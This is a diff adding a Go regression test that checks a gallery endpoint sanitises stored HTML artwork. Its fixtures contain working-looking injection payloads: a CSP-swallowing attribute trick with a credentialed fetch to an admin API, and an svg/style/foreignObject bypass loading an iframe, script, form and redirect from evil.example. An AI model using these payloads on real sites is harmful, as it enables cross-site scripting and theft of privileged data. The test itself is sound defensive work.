@@ -1070,3 +1070,125 @@ func TestPelicanRefusalStopReasonNoteAndAnthropicDeepSeekSkip(t *testing.T) {
 		}
 	}
 }
+
+func TestPelicanGalleryHardensLegacyStoredHTML(t *testing.T) {
+	s, _, _, _ := testSetup(t)
+	poisonID := "d1d1d1d1d1d1d1d1d1d1d1d1d1d1d1d1"
+	peerID := "d2d2d2d2d2d2d2d2d2d2d2d2d2d2d2d2"
+
+	// Persist a pre-fix corrupted row (simulating legacy stored HTML where
+	// <head data-x=">"> swallowed the CSP <meta> inside an attribute value).
+	legacyPoison := `<!DOCTYPE html><html><head data-x="><meta http-equiv="Content-Security-Policy" content="` + pelican.StrictCSP + `">">` +
+		`<script>fetch('/api/admin/feedback',{credentials:'include'});</script></head><body>` +
+		`<svg viewBox="0 0 100 100"><circle cx="50" cy="50" r="30"/><rect x="10" y="10" width="20" height="20"/></svg></body></html>`
+	feats := pelican.ExtractFeatures(legacyPoison)
+	featJSON, _ := json.Marshal(feats)
+	now := time.Now().UTC()
+	if err := s.store.SavePelicanArtwork(context.Background(), history.PelicanArtwork{
+		ReportID:     poisonID,
+		Model:        "glm-4.6",
+		ModelCanon:   integrity.CanonModel("glm-4.6"),
+		Family:       integrity.ModelFamily("glm-4.6"),
+		CreatedAt:    now.Format(time.RFC3339),
+		ExpiresAt:    now.Add(time.Hour).Unix(),
+		Source:       "web",
+		HasSVG:       true,
+		ElementCount: 2,
+		HTMLBytes:    len(legacyPoison),
+		FeaturesJSON: string(featJSON),
+		HTML:         legacyPoison,
+	}); err != nil {
+		t.Fatal(err)
+	}
+	seedPelicanArtwork(t, s, peerID, "glm-4.6", "web", samplePelicanHTML("4444", "#dbeafe", "#2563eb"), 95)
+
+	wantPrefix := `<head><meta http-equiv="Content-Security-Policy" content="` + pelican.StrictCSP + `">`
+
+	// 1. Serving the legacy row directly as mine MUST harden its HTML.
+	reqMine := httptest.NewRequest("GET", "/api/reports/"+poisonID+"/pelican", nil)
+	reqMine.SetPathValue("id", poisonID)
+	recMine := httptest.NewRecorder()
+	s.pelicanGallery(recMine, reqMine)
+	if recMine.Code != 200 {
+		t.Fatalf("expected 200 for poison mine gallery, got %d: %s", recMine.Code, recMine.Body.String())
+	}
+	var galMine pelicanGalleryResponse
+	if err := json.Unmarshal(recMine.Body.Bytes(), &galMine); err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(galMine.Mine.HTML, wantPrefix) || strings.Contains(galMine.Mine.HTML, "data-x=") {
+		t.Fatalf("pelicanGallery did not harden legacy mine HTML: %s", galMine.Mine.HTML)
+	}
+
+	// 2. Serving the legacy row as a same-model peer MUST also harden its HTML.
+	reqPeer := httptest.NewRequest("GET", "/api/reports/"+peerID+"/pelican", nil)
+	reqPeer.SetPathValue("id", peerID)
+	recPeer := httptest.NewRecorder()
+	s.pelicanGallery(recPeer, reqPeer)
+	if recPeer.Code != 200 {
+		t.Fatalf("expected 200 for peer gallery, got %d: %s", recPeer.Code, recPeer.Body.String())
+	}
+	var galPeer pelicanGalleryResponse
+	if err := json.Unmarshal(recPeer.Body.Bytes(), &galPeer); err != nil {
+		t.Fatal(err)
+	}
+	foundHardenedPeer := false
+	for _, p := range galPeer.Peers {
+		if p.ReportID == poisonID {
+			if !strings.Contains(p.HTML, wantPrefix) || strings.Contains(p.HTML, "data-x=") {
+				t.Fatalf("pelicanGallery did not harden legacy peer HTML: %s", p.HTML)
+			}
+			foundHardenedPeer = true
+		}
+	}
+	if !foundHardenedPeer {
+		t.Fatalf("expected legacy peer %s in same-model gallery peers, got %d peers", poisonID, len(galPeer.Peers))
+	}
+
+	// 3. Stored v0.1.174 foreign-content <svg><style><foreignObject> bypass row MUST
+	//    be completely neutralized at serve time (0 iframe/meta-refresh/script-src/form).
+	svgStyleBypassID := "d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3d3"
+	svgStyleBypass := `<!DOCTYPE html><html><head><meta http-equiv="Content-Security-Policy" content="` + pelican.StrictCSP + `"></head>` +
+		`<body><svg viewBox="0 0 100 100"><style><foreignObject>` +
+		`<iframe src="https://evil.example/i11036-iframe"></iframe>` +
+		`<meta http-equiv="refresh" content="0;url=https://evil.example/i11036-meta"/>` +
+		`<script src="https://evil.example/i11036.js"></script>` +
+		`<form action="https://evil.example/i11036-form"><input name="x"/></form>` +
+		`</foreignObject></style><circle cx="50" cy="50" r="30"></circle><rect x="10" y="10" width="20" height="20"></rect></svg></body></html>`
+	if err := s.store.SavePelicanArtwork(context.Background(), history.PelicanArtwork{
+		ReportID:     svgStyleBypassID,
+		Model:        "glm-4.6",
+		ModelCanon:   integrity.CanonModel("glm-4.6"),
+		Family:       integrity.ModelFamily("glm-4.6"),
+		CreatedAt:    now.Format(time.RFC3339),
+		ExpiresAt:    now.Add(time.Hour).Unix(),
+		Source:       "web",
+		HasSVG:       true,
+		ElementCount: 2,
+		HTMLBytes:    len(svgStyleBypass),
+		FeaturesJSON: string(featJSON),
+		HTML:         svgStyleBypass,
+	}); err != nil {
+		t.Fatal(err)
+	}
+	reqBypass := httptest.NewRequest("GET", "/api/reports/"+svgStyleBypassID+"/pelican", nil)
+	reqBypass.SetPathValue("id", svgStyleBypassID)
+	recBypass := httptest.NewRecorder()
+	s.pelicanGallery(recBypass, reqBypass)
+	if recBypass.Code != 200 {
+		t.Fatalf("expected 200 for svg-style bypass gallery, got %d: %s", recBypass.Code, recBypass.Body.String())
+	}
+	var galBypass pelicanGalleryResponse
+	if err := json.Unmarshal(recBypass.Body.Bytes(), &galBypass); err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(galBypass.Mine.HTML, wantPrefix) {
+		t.Fatalf("pelicanGallery missing strict CSP on hardened svg-style bypass row: %s", galBypass.Mine.HTML)
+	}
+	lowerBypass := strings.ToLower(galBypass.Mine.HTML)
+	for _, forbidden := range []string{"evil.example", "foreignobject", "<iframe", "refresh", "<form", "i11036"} {
+		if strings.Contains(lowerBypass, forbidden) {
+			t.Fatalf("pelicanGallery leaked %q from stored svg-style bypass row: %s", forbidden, galBypass.Mine.HTML)
+		}
+	}
+}
